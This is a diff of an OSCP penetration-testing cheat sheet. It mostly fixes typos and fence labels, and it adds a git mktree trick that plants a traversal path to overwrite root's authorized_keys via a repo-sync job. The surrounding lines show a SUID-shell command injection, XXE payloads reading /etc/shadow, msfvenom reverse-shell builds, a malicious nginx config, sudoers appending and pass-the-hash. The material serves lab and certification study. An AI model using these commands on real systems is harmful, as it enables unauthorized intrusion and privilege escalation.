@@ -47,7 +47,7 @@ This repository describes cheat sheet and knowledge for OSCP.
     - [Generate wordlist](#generate-wordlist)
   - [Webpages](#webpages)
     - [Hashes](#hashes)
-    - [craskstation](#craskstation)
+    - [crackstation](#crackstation)
 - [Brute Force Attack](#brute-force-attack)
   - [File](#file)
       - [dirb](#dirb)
@@ -127,6 +127,7 @@ This repository describes cheat sheet and knowledge for OSCP.
 - [JDI](#jdi)
 - [Git](#git)
   - [Dump .git](#dump-git)
+  - [Plumbing bypass for path-traversal writes (mktree vs update-index)](#plumbing-bypass-for-path-traversal-writes-mktree-vs-update-index)
 - [Recover deleted file](#recover-deleted-file)
 - [PostgreSQL](#postgresql-1)
   - [Unix socket forwarding](#unix-socket-forwarding-1)
@@ -164,7 +165,7 @@ This repository describes cheat sheet and knowledge for OSCP.
   - [SMB](#smb)
     - [smbclient](#smbclient)
     - [smbmap](#smbmap)
-    - [Test auhtneitcation via SMB](#test-auhtneitcation-via-smb)
+    - [Test authentication via SMB](#test-authentication-via-smb)
   - [mount](#mount)
   - [Extract image from PDF](#extract-image-from-pdf)
 - [Windows command](#windows-command)
@@ -252,7 +253,7 @@ nmap -sV -T4 -Pn <Target IP Address>
 `-p`: Specify range of ports. Scan all ports (1-65535) if using the option `-p-`  
 
 ### UDP scanning
-```
+```shell
 sudo nmap -sU -p- $IP --min-rate=10000 -v
 ```
 
@@ -266,18 +267,18 @@ This tool is faster tool than nmap.
 https://github.com/RustScan/RustScan
 
 #### Basic command
-```
+```shell
 rustscan -a <target ip> -- <nmap options>
 ```
 
 #### Detect service and version
 Detect service and versions in 22/tcp and 80/tcp
-```
+```shell
 rustscan -a $IP --ports 22,80 -- -sC -sV
 ```
 
 #### Enumeration for UDP
-```
+```shell
 rustscan -a $IP --udp -- -Pn -T4
 ```
 
@@ -340,25 +341,25 @@ https://github.com/itm4n/PrintSpoofer
 enum4linux-ng is an enumeration tool for Windows and SMB information.
 [enum4linux-ng](https://github.com/cddmp/enum4linux-ng)
 
-```
+```shell
 enum4linux-ng  -u $User -p $Password $IP
 ```
 
 ## Linux Privilege Escalation
 ### LinPEAS
 LinePEAS is a script which detect the possible path to escalate privilege on Linux etc...
-```
+```text
 https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS
 ```
 
 ### pspy
 Monitoring process tool in real time.
-```
+```text
 https://github.com/DominicBreuker/pspy
 ```
 
 Monitoring the process at an interval of 1ms. (If the interval value is not set, the default interval is 100ms.)
-```
+```shell
 ./pspy64 -i 1
 ```
 
@@ -371,7 +372,7 @@ ls -la /opt /srv /etc/<app>                 # locate the service's config/binary
 ```
 Generic wins once you can talk to a service that executes as root:
 - **Unescaped shell-template argument injection**: if the service builds a command from user input without escaping, break out of the quoting and chain your own command. Drop a SUID shell for stable root.
-```
+```shell
 # template:  cmd -p'{{ arg }}'   ->   set arg to:
 ';cp /bin/bash /tmp/0;chmod 6755 /tmp/0;'
 # then as any user:
@@ -446,7 +447,7 @@ GetUserSPNs.py enumerates the user accounts with SPN, and get the TGS.
 This TGS is used for password cracking by using hashcat.
 
 
-```
+```shell
 GetUserSPNs.py -request -dc-ip $IP $Domain/SVC_TGS -save -outputfile GetUserSPNs.out
 ```
 
@@ -471,20 +472,20 @@ We can set the following variables when specifying the list file:
 A tool to get the plain password from hashed one.
 
 #### Example
-```
+```shell
 john --wordlist=rockyou.txt hash.txt
 ```
 
 ## hashcat
 A tool to get the plain password from hashed one.
-```
+```shell
 hashcat -m <mode> -o <output file> <hashed password file> <wordlist file>
 ```
 Modes are defined in the following page.
 https://hashcat.net/wiki/doku.php?id=example_hashes
 
 For example, if we want to decrypt SHA-512 hash value + salt by using rockyou.txt, we should run the following command:
-```
+```shell
 hashcat -m 1710 -o cracked.txt hash.txt rockyou.txt
 ```
 , then, the above command outputs cracked password to cracked.txt.
@@ -509,25 +510,25 @@ Webpages to get the plain password from hashed one, as follows:
 ### Hashes
 https://hashes.com/en/decrypt/hash
 
-### craskstation
+### crackstation
 https://crackstation.net/
 
 # Brute Force Attack
 
 ## File
 #### dirb
-```
+```shell
 dirb $URL -X <extension list separated by comma (e.g. .sh, .pl, .txt, .php, .py)>
 ```
 
 ### gobuster
-```
+```shell
 gobuster dir -x .sh, .pl, .txt, .php, .py -u <target url> -w /usr/share/wordlists/dirb/common.txt -t 100
 ```
 
 ## Directory
 ### dirb
-```
+```shell
 dirb <target url>
 ```
 
@@ -546,17 +547,17 @@ dirsearch -u <target url>
 ## subdomains
 ### gobuster
 Find Vhosts:
-```
+```shell
 gobuster vhost -w /usr/share/seclists/Discovery/DNS/bitquark-subdomains-top100000.txt -u $URL --append-domain
 ```
 
 Find DNS subdomains:
-```
+```shell
 gobuster dns -d $Domain -w /usr/share/seclists/Discovery/DNS/bitquark-subdomains-top100000.txt
 ```
 
 ### ffuf
-```
+```shell
 ffuf -w /usr/share/seclists/Discovery/DNS/bitquark-subdomains-top100000.txt -H "Host: FUZZ.<basedomain>" -u $URL
 ```
 
@@ -577,12 +578,12 @@ https://github.com/ticarpi/jwt_tool
 
 
 #### tampering
-```
+```shell
 python jwt_tool.py <JWT> -T
 ```
 
 #### exploit
-```
+```shell
 python jwt_tool.py <JWT> -X <parameter>
 ```
 The parameter can be specified as follow:  
@@ -598,7 +599,7 @@ The parameter can be specified as follow:
 https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/README.md
 
 ## How to identify the Vulnerability SSTI?
-```
+```text
 ${{<%[%’”}}%\.
 ```
 https://medium.com/@aslam.mahimkar/hackthebox-busqueda-writeup-c4ae57a89fd4
@@ -736,7 +737,7 @@ docker run --rm -it -v "$PWD:/pwd" trufflesecurity/trufflehog:latest github --re
 https://github.com/payloadbox/xxe-injection-payload-list
 
 ## LFI by XXE
-```
+```xml
 <!--?xml version="1.0" ?-->
 <!DOCTYPE replace [<!ENTITY ent SYSTEM "file:///etc/shadow"> ]>
 <userInfo>
@@ -746,7 +747,7 @@ https://github.com/payloadbox/xxe-injection-payload-list
 ```
 ## Get PHP file by XXE
 
-```
+```xml
 <!DOCTYPE replace [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php"> ]>
 <contacts>
   <contact>
@@ -761,15 +762,15 @@ https://github.com/payloadbox/xxe-injection-payload-list
 # Fuzz
 ## ffuf
 ### Basic usage
-```
+```shell
 ffuf -request <request file> -request-proto http -w <wordlist (e.g. SecList)>
 ```
 ### Special Character Fuzz
-```
+```shell
 ffuf -request test_spchars.req -request-proto http -w /usr/share/seclists/Fuzzing/special-chars.txt
 ```
 test_spchars.req is defined as follows [Hack the box: Busqueda](https://app.hackthebox.com/machines/Busqueda):
-```
+```http
 POST /search HTTP/1.1
 Host: searcher.htb
 Content-Length: 25
@@ -788,11 +789,11 @@ engine=Google&query=abcdeFUZZ
 ```
 
 ### Subdomain Fuzz
-```
+```shell
 ffuf -request test_subdomain.req -request-proto http -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
 ```
 test_subdomain.req is defined as follows ([Hack the box: updown](https://app.hackthebox.com/machines/UpDown)):
-```
+```http
 POST / HTTP/1.1
 Host: FUZZ.siteisup.htb
 Content-Length: 36
@@ -815,7 +816,7 @@ site=http%3A%2F%2Fgoogle.com&debug=1
 puttygen ssh_key_file -O private-openssh -o id_rsa
 ```
 The "ssh_key_file" is the putty private key, such as:
-```
+```shell
 echo "PuTTY-User-Key-File-3: ssh-rsa
  Encryption: none
  Comment: rsa-key-20230519
@@ -903,7 +904,7 @@ The UNIX socket (e.g. /var/run/postgresql/.s.PGSQL.5432) exists for the lifetime
 Direct remote access to UNIX sockets is impossible by design.
 SSH is used as a transport: the remote SSH process connects locally to the UNIX socket and forwards traffic.
 Example:
-```
+```shell
 ssh -N -L /tmp/.s.PGSQL.5432:/var/run/postgresql/.s.PGSQL.5432 user@target
 psql -h /tmp -p 5432 -U postgres
 ```
@@ -982,7 +983,7 @@ python3 -c 'import pty;pty.spawn("/bin/bash")'
 ```
 ## echo
 ```shell
-echo 'os.system('/bin/bash')'
+python3 -c "import os;os.system('/bin/bash')"
 ```
 ## bash
 ```shell
@@ -998,9 +999,24 @@ jd-gui <filename>
 # Git
 ## Dump .git
 https://github.com/arthaud/git-dumper
-```
+```shell
 git-dumper http://siteisup.htb/dev/.git dev
 ```
+
+## Plumbing bypass for path-traversal writes (mktree vs update-index)
+`git update-index --cacheinfo <mode>,<blob>,<path>` and `git add` both reject a `path` containing `..` (`error: Invalid path`). That check lives in the CLI-level commands, not in Git's object model: a tree object has no such restriction. Useful whenever a privileged process (root cron/timer, CI runner, Gitea/Gitlab "template sync" style job) takes an untrusted path *from inside a git repo's contents* and joins it onto a staging directory without sanitizing it — plant the traversal in the tree directly:
+```shell
+echo '<payload content, e.g. an SSH pubkey>' > payload
+BLOB=$(git hash-object -w payload)
+printf '100644 blob %s\t../../../../root/.ssh/authorized_keys\n' "$BLOB" | git mktree
+# -> prints a tree hash; older git's mktree does not validate '/' or '..' in the path field
+TREE=<tree hash from above>
+COMMIT=$(git commit-tree $TREE -p HEAD -m x)
+git push origin $COMMIT:refs/heads/main
+```
+Then trigger whatever consumes the repo's tree (a template-flagged repo in Gitea, a CI job, a sync script) and wait for it to write the path through.
+
+Reference: HackTheBox "Nexus" (root via `gitea-template-sync` systemd timer).
 
 # Recover deleted file
 When the file is deleted, the metadata of the file is deleted from the filesystem.
@@ -1038,7 +1054,7 @@ Do you know if there is any way to get them back?
 ## Unix socket forwarding
 [Unix Socket Forwarding](#unix-socket-forwarding)
 ## Run command
-```
+```sql
 CREATE TABLE cmd_exec(cmd_output text);
 COPY cmd_exec FROM PROGRAM 'id';
 SELECT * FROM cmd_exec;
@@ -1049,30 +1065,30 @@ SELECT * FROM cmd_exec;
 
 ## Basic command
 ### Show allowing commands as root user
-```
+```shell
 sudo -l
 ```
 
 ### Run command as other user
-```
+```shell
 sudo -u <user> <command>
 ```
 e.g.
-```
+```shell
 sudo -u <user> /bin/bash
 ```
 ### Show file type
-```
+```shell
 file <file name>
 ```
 
 ### Show the strings of printable characters in files
-```
+```shell
 strings <file name>
 ```
 
 ### Read from standard input and write to standard output and files
-```
+```shell
 echo <text> | tee -a <file>
 ```
 
@@ -1105,13 +1121,13 @@ When we send the payload the encoded command, add decoding command:
 ### rlwrap
 https://linux.die.net/man/1/rlwrap
 #### nc (Listen port 9001)
-```
+```shell
 rlwrap -cAr nc -lnvp 9001
 ```
 
 ### Extract information from /etc/passwd
 Extract information except "false", "nologin", and "sync" from /etc/passwd
-```
+```shell
 cat /etc/passwd | grep -v -e false -e nologin -e sync
 ```
 false, nologin: Disallow login
@@ -1134,7 +1150,7 @@ echo "mtz    ALL=(ALL:ALL) ALL" | tee -a /etc/sudoers
 ## Docker
 ### Get a subsection in JSON format
 https://docs.docker.com/reference/cli/docker/inspect/
-```
+```shell
 docker inspect --format='{{json .Config}}' $INSTANCE_ID
 ```
 
@@ -1163,11 +1179,11 @@ If set sid to /bin/bash, the user can run /bin/bash as root by using "-p" option
 ### Run files with suid
 The privileged mode can be run if the suid for the script is enabled. 
 For example, if we want to run the script, named '.suid_bash', with root privilege, 
-```
+```text
 -rwsr-sr-x 1 root  root  1113504 Jul 22  2020  .suid_bash
 ```
 we should run the following command: 
-```
+```shell
 ./.suid_bash -p
 ```
 https://stackoverflow.com/questions/63689353/suid-binary-privilege-escalation
@@ -1175,7 +1191,7 @@ https://stackoverflow.com/questions/63689353/suid-binary-privilege-escalation
 
 ## DNS
 ### Specify referred DNS server
-```
+```shell
 nslookup
 server <DNS Server>
 ```
@@ -1189,7 +1205,7 @@ dig axfr @$IP
 
 ### For checking DNS poisoning 
 DNS lookup utility used to verify if DNS poisoning (A or PTR records) has successfully propagated.
-```
+```shell
 dig intern.build.vl @10.129.70.142   # Check Forward Record
 dig -x 10.10.15.186 @10.129.70.142  # Check Reverse Record (PTR)
 ``` 
@@ -1197,7 +1213,7 @@ dig -x 10.10.15.186 @10.129.70.142  # Check Reverse Record (PTR)
 
 ## String Processing
 ### Remove white spaces
-```
+```shell
 sed 's/ //g'
 ```
 
@@ -1240,16 +1256,16 @@ We may access the smb server by using smbclient. For example,
 smbclient //$IP/general
 ```
 
-### Test auhtneitcation via SMB
+### Test authentication via SMB
 Test authentication via SMB protocol
-```
+```shell
 crackmapexec smb $IP -u $User  -p $Password --domain $Domain
 ```
 
 ## mount
 Mount the Windows directory via CIFS by using mount command.
 The advantage is that we can run the command, such as viewing a file, on the linux platform. 
-```
+```shell
 mount -t cifs -o username=guest //$IP/<disk> /mnt/<disk>
 ```
 
@@ -1265,25 +1281,25 @@ pdfimages in.pdf outputimage
 # Windows command
 ## Powershell
 ### Create New file
-```
+```powershell
 New-Item <filename> -Type File
 ```
 
 ### Display the contents of a text file
-```
+```powershell
 type <filename>
 ```
 
 ### Get a file via HTTP (equivalent to wget)
-```
+```powershell
 Invoke-WebRequest -Uri http://example.com/file.zip -OutFile C:\path\to\save\file.zip
 ```
-```
+```powershell
 iwr http://example.com/file.zip -OutFile C:\path\to\save\file.zip
 ```
 
 ### Check privilege
-```
+```powershell
 whoami /priv
 ```
 
@@ -1305,7 +1321,7 @@ end backup
 ```
 
 Run this script on Powershell
-```
+```powershell
 diskshadow /s script
 ```
 
@@ -1313,7 +1329,7 @@ After diskshadow, the backup copy script is implemented as follows:
 [BackupCopy.ps1](tools/BackupCopy/BackupCopy.ps1)
 
 Finally, run BackupCopy.ps1.
-```
+```powershell
 powershell -File BackupCopy.ps1 -Source "Z:\Windows\System32\Config\SYSTEM" -Destination "C:\TempShadow\SYSTEM.copy"
 
 powershell -File BackupCopy.ps1 -Source "Z:\Windows\System32\Config\SAM" -Destination "C:\TempShadow\SAM.copy"
@@ -1323,7 +1339,7 @@ powershell -File BackupCopy.ps1 -Source "Z:\Windows\System32\Config\SAM" -Destin
 Windows sends the NTLM Hash instead of plain password.
 
 We don't have to know the plain password to logon.
-```
+```shell
 psexec.py -hashes :$Hash $User@$IP
 ```
 Our best friend, called ChatGPT, said that wmiexec.py, Evil-WinRM, crackmapxec can also logon by using NTLM hash.
@@ -1332,11 +1348,11 @@ Our best friend, called ChatGPT, said that wmiexec.py, Evil-WinRM, crackmapxec c
 # Python
 ## Run HTTP Server
 ### python3
-```
+```shell
 python -m http.server <port>
 ```
 ### python2
-```
+```shell
 python -m SimpleHTTPServer <port>
 ```
 
@@ -1347,12 +1363,12 @@ https://github.com/salvatore-abello/python-ctf-cheatsheet/blob/main/pyjails/READ
 ## Remote Access
 ### wmiexec.py
 [wmiexec.py](https://github.com/fortra/impacket/blob/master/examples/wmiexec.py)
-```
+```shell
 wmiexec.py $Domain/$User:$Password@$IP
 ```
 
 ### evil-winrm
-```
+```shell
 evil-winrm -i $IP -u $User -p $Password
 ```
 
@@ -1397,7 +1413,7 @@ https://github.com/rootsecdev/dfunc-bypasser
 Python2 (original):
 https://github.com/teambi0s/dfunc-bypasser/tree/master
 
-```
+```shell
 python dfunc-bypasser.py --url https://example.com/phpinfo.php
 ```
 
@@ -1407,7 +1423,7 @@ We can access ``phar://<phar file>/<.php filename>``
 
 # Reverse shell
 ## php-reverse-shell
-```
+```text
 https://pentestmonkey.net/tools/web-shells/php-reverse-shell
 ```
 
@@ -1436,26 +1452,26 @@ Refer  [msfvenom](#msfvenom)
 # Metasploit
 ## meterpreter
 ## Get system info
-```
+```console
 sysinfo
 ```
 ### Start shell
-```
+```console
 shell
 ```
 
 ### Upload file from Metasploit host to target
-```
+```console
 upload <filepath>
 ```
 
 ### Download file from target to Metasploit host
-```
+```console
 download <filepath>
 ```
 
 ### Load powershell and run
-```
+```console
 load powershell
 powershell_shell
 ```
@@ -1464,11 +1480,11 @@ This tool creates a payload, such as reverse shell, embedded in a file.
 
 ### Windows
 #### exe
-```
+```shell
 msfvenom -p windows/shell_reverse_tcp LHOST=<lhost> LPORT=<lport> -e x86/shikata_ga_nai -f exe -o evil.exe
 ```
 #### exe-service
-```
+```shell
 msfvenom -p windows/shell_reverse_tcp LHOST=<lhost> LPORT=<lport> -e x86/shikata_ga_nai -f exe-service -o evil.exe
 ```
 
@@ -1482,7 +1498,7 @@ sudo -l
 ```
 
 Create the following conf file to access '/':
-```
+```nginx
 user root;
 worker_processes 4;
 pid /tmp/nginx.pid;
@@ -1501,7 +1517,7 @@ http {
 ```
 
 Run the nginx by using malicious conf file.
-```
+```shell
 sudo nginx -c /tmp/exploit.conf
 ```
 
@@ -1510,7 +1526,7 @@ Then, we can get a file by curl command.
 curl 127.0.0.1:1337/root/root.txt
 ```
 or access the target by ssh with root privilege:
-```
+```shell
 ssh-keygen
 <snip...>
 
@@ -1521,13 +1537,13 @@ ssh -i root root@<target ip>
 # Kubernetes (k8s)
 ## Get a list of pods
 The pods information are extracted from the following URL (kubelet).
-```
+```text
 https://$IP:10250/pods
 ```
 
 ## Get token
 Location of token:
-```
+```text
 /var/run/secrets/kubernetes.io/serviceaccount/token
 ```
 
@@ -1539,7 +1555,7 @@ Note that `nginx` is an example for k8s service.
 
 ## Get certificate
 Location of cert
-```
+```text
 /var/run/secrets/kubernetes.io/serviceaccount/ca.crt
 ```
 If the RCE vulnerability is existed, the certificate is obtained by:
